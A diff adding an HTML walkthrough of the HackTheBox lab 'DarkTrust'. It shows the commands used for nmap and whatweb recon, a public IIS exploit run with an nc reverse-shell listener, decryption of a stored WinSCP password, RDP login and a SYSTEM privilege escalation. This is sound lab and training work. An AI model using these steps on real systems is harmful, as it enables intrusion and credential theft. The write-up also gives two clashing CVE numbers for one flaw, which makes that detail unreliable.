@@ -1,0 +1,177 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description" content="Offensive security writeup — penetration testing lab walkthrough.">
+    <meta name="keywords" content="penetration testing, pentesting, OSCP, TryHackMe, cybersecurity, ethical hacking">
+    <meta name="author" content="Darkstar">
+    <meta name="robots" content="index, follow">
+    <title>Hackthebox - DarkTrust - Walkthrough — Darkstar</title>
+    <link rel="icon" href="/favicon.svg" type="image/svg+xml">
+
+    <script src="../../../assets/js/theme.js"></script>
+    <link rel="stylesheet" href="../../../assets/css/writeup.css">
+    <link rel="stylesheet" href="../../../assets/css/global.css">
+    <link rel="stylesheet" href="../../../assets/css/index.css">
+    <link rel="stylesheet" href="../../../assets/css/code.css">
+    <link rel="stylesheet" href="../../../assets/css/explain.css">
+
+    <script src="../../../assets/js/nav.js" defer></script>
+    <script src="../../../assets/js/footer.js" defer></script>
+    <script src="../../../assets/js/zoomer.js" defer></script>
+    <script src="../../../assets/js/writeup.js" defer></script>
+</head>
+<body>
+    <!-- Site header is injected by assets/js/nav.js -->
+    <main>
+        <article class="writeup">
+            <div class="lab-header">
+                <h1 class="lab-title">Hackthebox - DarkTrust - Walkthrough</h1>
+
+                <ul class="lab-meta">
+                    <li><strong>Date</strong> 2026-12-20</li>
+                    <li><strong>Platform</strong> HackTheBox</li>
+                    <li><strong>Difficulty</strong> Medium</li>
+                    <li><strong>Team</strong> <span class="team-badge red">Red Team</span></li>
+                    <li><strong>Link</strong> <a href="https://app.hackthebox.com/machines/DarkTrust" target="_blank" rel="noopener noreferrer">Open Lab ↗</a></li>
+                    <li><strong>Tags</strong> <span class="tag">Windows</span> <span class="tag">asp.net</span> <span class="tag">CVE</span></li>
+                </ul>
+            </div>
+
+            <section class="writeup-section">
+                <h2 class="section-title">Summary</h2>
+
+                <p>Scanning the target reveals a web server running on port 443. Further inspection shows that the service is vulnerable to CVE-2026-142748, also known as NemesIIS, which we exploit to get a reverse shell. While enumerating the filesystem, we find a WinSCP.ini file containing a stored password. We decrypt it and use it to gain access as the local user Sarah. Further enumeration shows that the host is vulnerable to TrustFall (CVE-2026-88235), a local privilege escalation flaw. We use a public proof of concept to get a shell as NT AUTHORITY\SYSTEM, resulting in a complete takeover of the machine.</p>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Reconnaissance</h2>
+
+                <p>Lets start off with an nmap scan:</p>
+                <div class="command-wrapper output-block">
+    <div class="output-label">sudo nmap -p- -T4 -A darktrust.com</div>
+    <pre><code data-copy-content="PORT     STATE SERVICE       VERSION&#10;443/tcp  open  ssl/https?&#10;| ssl-cert: Subject: commonName=DarkTrust&#10;| Subject Alternative Name: DNS:DarkTrust&#10;| Not valid before: 2026-12-10T05:40:49&#10;|_Not valid after:  2126-12-10T05:50:44&#10;|_ssl-date: TLS randomness does not represent time&#10;| tls-alpn: &#10;|   h2&#10;|_  http/1.1&#10;3389/tcp open  ms-wbt-server Microsoft Terminal Services&#10;|_ssl-date: TLS randomness does not represent time&#10;| rdp-ntlm-info: &#10;|   Target_Name: DARKTRUST&#10;|   NetBIOS_Domain_Name: DARKTRUST&#10;|   NetBIOS_Computer_Name: DARKTRUST&#10;|   DNS_Domain_Name: DarkTrust&#10;|   DNS_Computer_Name: DarkTrust&#10;|   Product_Version: 10.0.26100&#10;|_  System_Time: 2026-12-20T21:15:09+00:00&#10;| ssl-cert: Subject: commonName=DarkTrust&#10;| Not valid before: 2026-12-08T15:20:03&#10;|_Not valid after:  2027-06-09T15:20:03&#10;Warning: OSScan results may be unreliable because we could not find at least 1 open and 1 closed port&#10;Device type: general purpose&#10;Running (JUST GUESSING): Microsoft Windows 2022|11|2012|2016 (88%)&#10;OS CPE: cpe:/o:microsoft:windows_server_2022 cpe:/o:microsoft:windows_11 cpe:/o:microsoft:windows_server_2012:r2 cpe:/o:microsoft:windows_server_2016&#10;Aggressive OS guesses: Microsoft Windows Server 2022 (88%), Microsoft Windows 11 24H2 (85%), Microsoft Windows Server 2012 R2 (85%), Microsoft Windows Server 2016 (85%)&#10;No exact OS matches for host (test conditions non-ideal).&#10;Network Distance: 2 hops&#10;Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows&#10;&#10;TRACEROUTE (using port 443/tcp)&#10;HOP RTT     ADDRESS&#10;1   6.73 ms 10.10.14.1&#10;2   7.05 ms 10.129.238.130&#10;">PORT     STATE SERVICE       VERSION
+443/tcp  open  ssl/https?
+| ssl-cert: Subject: commonName=DarkTrust
+| Subject Alternative Name: DNS:DarkTrust
+| Not valid before: 2026-12-10T05:40:49
+|_Not valid after:  2126-12-10T05:50:44
+|_ssl-date: TLS randomness does not represent time
+| tls-alpn: 
+|   h2
+|_  http/1.1
+3389/tcp open  ms-wbt-server Microsoft Terminal Services
+|_ssl-date: TLS randomness does not represent time
+| rdp-ntlm-info: 
+|   Target_Name: DARKTRUST
+|   NetBIOS_Domain_Name: DARKTRUST
+|   NetBIOS_Computer_Name: DARKTRUST
+|   DNS_Domain_Name: DarkTrust
+|   DNS_Computer_Name: DarkTrust
+|   Product_Version: 10.0.26100
+|_  System_Time: 2026-12-20T21:15:09+00:00
+| ssl-cert: Subject: commonName=DarkTrust
+| Not valid before: 2026-12-08T15:20:03
+|_Not valid after:  2027-06-09T15:20:03
+Warning: OSScan results may be unreliable because we could not find at least 1 open and 1 closed port
+Device type: general purpose
+Running (JUST GUESSING): Microsoft Windows 2022|11|2012|2016 (88%)
+OS CPE: cpe:/o:microsoft:windows_server_2022 cpe:/o:microsoft:windows_11 cpe:/o:microsoft:windows_server_2012:r2 cpe:/o:microsoft:windows_server_2016
+Aggressive OS guesses: Microsoft Windows Server 2022 (88%), Microsoft Windows 11 24H2 (85%), Microsoft Windows Server 2012 R2 (85%), Microsoft Windows Server 2016 (85%)
+No exact OS matches for host (test conditions non-ideal).
+Network Distance: 2 hops
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+TRACEROUTE (using port 443/tcp)
+HOP RTT     ADDRESS
+1   6.73 ms 10.10.14.1
+2   7.05 ms 10.129.238.130
+</code></pre>
+</div>
+                <p>Interestingly the only services found are <b>https</b> and <b>RDP</b></p>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Enumeration</h2>
+
+                <p>Scanning the webpage with whatweb reveals interesting information:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="whatweb https://darktrust.com">└─$ whatweb https://darktrust.com</code></pre>
+</div>
+                <img src="images/vulnerable.png" class="lab-image zoomable" alt="">
+                <p>After doing some research I figured that this version of IIS in combination with the .NET version<br>
+is vulnerable to a, at the time of writing, newly discovered CVE; <a href="https://nvd.nist.gov/vuln/detail/cve-2026-105519" target="_blank" rel="noopener noreferrer">CVE-2026-105519</a> also known as NemesIIS.</p>
+                <p>I found the following <a href="https://github.com/l3tchupkt/NemesIIS-CVE-2026-142748" target="_blank" rel="noopener noreferrer">Proof of Concept</a> which I used to first check whether the server is really vulnerable.</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="python3 NemesIIS-CVE-2026-142748.py check --target &quot;https://darktrust.com&quot; --insecure">└─$ python3 NemesIIS-CVE-2026-142748.py check --target &quot;https://darktrust.com&quot; --insecure</code></pre>
+</div>
+                <img src="images/screenshot-20261221131149.png" class="lab-image zoomable" alt="">
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Exploitation</h2>
+
+                <p>Now that we know that the service is vulnerable, we can exploit it.
+ The first we do is generate a powershell reverse shell payload. We can do that using <a href="https://github.com/Th3D4rkst4r/RevshellGen" target="_blank" rel="noopener noreferrer">my own tool</a>. Now to finalize the exploit we execute the following two commands in order:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="nc -nvlp 5555">└─$ nc -nvlp 5555</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="python3 NemesIIS-CVE-2026-142748.py exec --target &quot;https://darktrust.com&quot; --cmd &quot;BASE64_PAYLOAD_HERE&quot; --insecure">└─$ python3 NemesIIS-CVE-2026-142748.py exec --target &quot;https://darktrust.com&quot; --cmd &quot;BASE64_PAYLOAD_HERE&quot; --insecure</code></pre>
+</div>
+                <p>The vulnerability has been successfully exploited:</p>
+                <img src="images/screenshot-20261221132758.png" class="lab-image zoomable" alt="">
+                <p>The flag is located at <b>C:\Users\svc_web\Desktop</b>:</p>
+                <img src="images/screenshot-20261221133227.png" class="lab-image zoomable" alt="">
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Post-Exploitation</h2>
+
+                <p>Exploring the filesystem shows that "WinSCP" is installed. A GUI program for transferring files over ssh.<br>
+I found <b>C:\Program Files\WinSCP\WinSCP.ini</b> which contains the following encrypted password:</p>
+                <img src="images/screenshot-20261221173900.png" class="lab-image zoomable" alt="">
+                <p>I transferred the content to  "<b>winscp.ini</b>" on kali.<br>
+We can use <b>WinSCPPasswdExtractor</b>, which can be installed using pipx to extract the password:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="pipx install WinSCPPasswdExtractor">└─$ pipx install WinSCPPasswdExtractor</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="WinSCPPasswdExtractor --path winscp.ini">└─$ WinSCPPasswdExtractor --path winscp.ini</code></pre>
+</div>
+                <img src="images/screenshot-20261221174551.png" class="lab-image zoomable" alt="">
+                <p>We can use these credentials to login over RDP as user Sarah:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="xfreerdp /v:darktrust.com /u:sarah /p:'PASSWORD'">└─$ xfreerdp /v:darktrust.com /u:sarah /p:'PASSWORD'</code></pre>
+</div>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Privilege Escalation</h2>
+
+                <p>I explored the system for a while but didn't find any misconfiguration or stored credentials.<br>
+So I extracted system information, something I should've done earlier, and checked for any publicly known exploits for this version of windows.</p>
+                <img src="images/screenshot-20261222002002.png" class="lab-image zoomable" alt="">
+                <p>After some research I figured that this relatively old build of Windows is vulnerable to a privilege escalation vulnerability known as <a href="https://nvd.nist.gov/vuln/detail/cve-2026-88235" target="_blank" rel="noopener noreferrer">CVE-2026-88235</a>. I found the following <a href="https://github.com/wa6n3r/CVE-2026-88235" target="_blank" rel="noopener noreferrer">proof of concept</a>. Its release page contains "<b>TrustFall.exe</b>" and "<b>payload.dll</b>"</p>
+                <div class="re-block">
+    <div class="re-label">Important</div>
+    <p>It is most important to check whether an exploit is safe to run when engaging a critical system.</p>
+</div>
+                <p>I transferred both files to <b>C:\Windows\Temp</b> and executed the following command:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content=".\TrustFall.exe run --payload payload.dll --shell">└─$ .\TrustFall.exe run --payload payload.dll --shell</code></pre>
+</div>
+                <img src="images/screenshot-20261222234508.png" class="lab-image zoomable" alt="">
+                <p>NT AUTHORITY\SYSTEM; full system compromise. Lets read the last flag:</p>
+                <img src="images/Wegottherootflag.png" class="lab-image zoomable" alt="">
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Conclusion</h2>
+
+                <p>From webpage to root; always keep your system up-to-date!<br>
+I hope you had as much fun as I did. Have a nice rest of your day.</p>
+            </section>
+        </article>
+    </main>
+
+    <footer>
+        Copyleft &copy; <span id="year"></span> &nbsp;·&nbsp; Darkstar
+    </footer>
+</body>
+</html>
